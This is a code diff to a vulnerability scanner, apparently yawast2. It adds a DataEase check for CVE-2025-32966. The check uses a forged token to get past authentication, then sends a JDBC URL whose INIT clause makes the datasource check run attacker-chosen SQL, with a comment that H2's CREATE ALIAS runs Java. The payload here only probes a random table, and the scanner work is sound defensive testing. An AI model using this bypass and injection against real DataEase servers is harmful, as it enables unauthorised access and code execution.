@@ -14,6 +14,7 @@ import (
 	"strings"
 
 	"github.com/adcaudill/yawast2/internal/engine"
+	"github.com/adcaudill/yawast2/internal/inject"
 	"github.com/adcaudill/yawast2/internal/stack"
 	"github.com/adcaudill/yawast2/pkg/finding"
 )
@@ -23,6 +24,7 @@ func init() { engine.Register(DataEase{}) }
 const (
 	ruleDataEaseGeo = "app.dataease.cve-2024-56511"
 	ruleDataEaseJWT = "app.dataease.cve-2025-49001"
+	ruleDataEaseH2  = "app.dataease.cve-2025-32966"
 )
 
 // DataEase checks DataEase's token filter for two ways past it, without
@@ -40,6 +42,14 @@ const (
 //     gets "getWriter() has already been called" back shows the controller
 //     ran behind the filter's 401.
 //
+// Through that token, CVE-2025-32966 (to 2.10.7): the datasource check
+// (/de2api/datasource/validate) connects to the H2 URL it is given, INIT
+// included, so the SQL there runs (H2's CREATE ALIAS runs Java). It posts
+// an in-memory H2 URL whose INIT selects from a table named yw<random>:
+// H2's error naming that table means the SQL ran. Nothing is saved (the
+// check only connects). The URL goes in both jdbc (2.10.4 on) and
+// jdbcUrl (earlier releases read it there); 2.10.8 refuses it.
+//
 // DataEase is the pages loading dataease.js; their directory is the base
 // (it is often under a context path, as /dataease/). Read-only GETs.
 // Validated on 2.10.3 (under /dataease), 2.10.7 and 2.10.11 in
@@ -49,14 +59,15 @@ type DataEase struct{}
 func (DataEase) Meta() engine.Meta {
 	return engine.Meta{
 		ID:   "apps.dataease",
-		Name: "DataEase authentication bypasses (CVE-2024-56511, CVE-2025-49001)",
+		Name: "DataEase authentication bypasses and H2 URL (CVE-2024-56511, CVE-2025-49001, CVE-2025-32966)",
 		Description: "On DataEase, asks its API through /geo/../ and with a token signed by a random secret: an answer " +
-			"behind the token filter means every API is reachable without credentials.",
+			"behind the token filter means every API is reachable without credentials. Through the token, has the datasource " +
+			"check connect to an in-memory H2 URL whose INIT selects from a random table: H2's error naming it means the SQL ran.",
 		Phase:         engine.PhaseActive,
 		Requires:      []engine.Requirement{stack.Needs(stack.Language, "java")},
 		Intrusiveness: engine.Safe,
 		Tags:          []string{"apps", "dataease", "java", "auth"},
-		Rules:         []string{ruleDataEaseGeo, ruleDataEaseJWT},
+		Rules:         []string{ruleDataEaseGeo, ruleDataEaseJWT, ruleDataEaseH2},
 	}
 }
 
@@ -142,6 +153,38 @@ func dataEaseJWT(ctx context.Context, env *engine.Env, base string) {
 	env.Emit(finding.Finding{RuleID: ruleDataEaseJWT, Confidence: finding.ConfidenceFirm,
 		Location: finding.Location{URL: env.Target.ResolveReference(&url.URL{Path: api}).String(), Method: http.MethodGet,
 			Parameter: "X-DE-TOKEN", ParameterIn: "header"}, Evidence: *ev})
+	dataEaseH2(ctx, env, base, token)
+}
+
+// dataEaseH2 has the datasource check connect to an in-memory H2 URL whose
+// INIT selects from a random table (CVE-2025-32966), with token.
+func dataEaseH2(ctx context.Context, env *engine.Env, base, token string) {
+	table := "YW" + strings.ToUpper(inject.Letters(10))
+	jdbc := "jdbc:h2:mem:yawast;INIT=SELECT * FROM " + table
+	conf, _ := json.Marshal(map[string]string{"jdbc": jdbc, "urlType": "jdbcUrl", "jdbcUrl": jdbc,
+		"username": "", "password": "", "driver": "org.h2.Driver"})
+	body, _ := json.Marshal(map[string]string{"name": "yawast", "type": "h2",
+		"configuration": base64.StdEncoding.EncodeToString(conf)})
+	endpoint := env.Target.ResolveReference(&url.URL{Path: base + "de2api/datasource/validate"}).String()
+	req, err := http.NewRequestWithContext(ctx, http.MethodPost, endpoint, bytes.NewReader(body))
+	if err != nil {
+		return
+	}
+	req.Header.Set("Content-Type", "application/json")
+	req.Header.Set("X-DE-TOKEN", token)
+	ex, err := env.HTTP.Do(req)
+	want := `Table \"` + table + `\" not found`
+	if err != nil || !bytes.Contains(ex.Body, []byte(want)) {
+		return
+	}
+	ev := ex.Evidence()
+	ev.Payload = string(conf)
+	ev.Highlight = table
+	ev.Data = map[string]string{"jdbc": jdbc, "shown": "the datasource check connected to an H2 URL whose INIT selected " +
+		"from " + table + ", and H2's error named the table: the INIT SQL ran (H2's CREATE ALIAS runs Java)"}
+	env.Emit(finding.Finding{RuleID: ruleDataEaseH2, Confidence: finding.ConfidenceCertain,
+		Location: finding.Location{URL: endpoint, Method: http.MethodPost, Parameter: "configuration", ParameterIn: "body"},
+		Evidence: ev})
 }
 
 // dataEaseToken is an HS256 token for user 1 signed with a random secret.
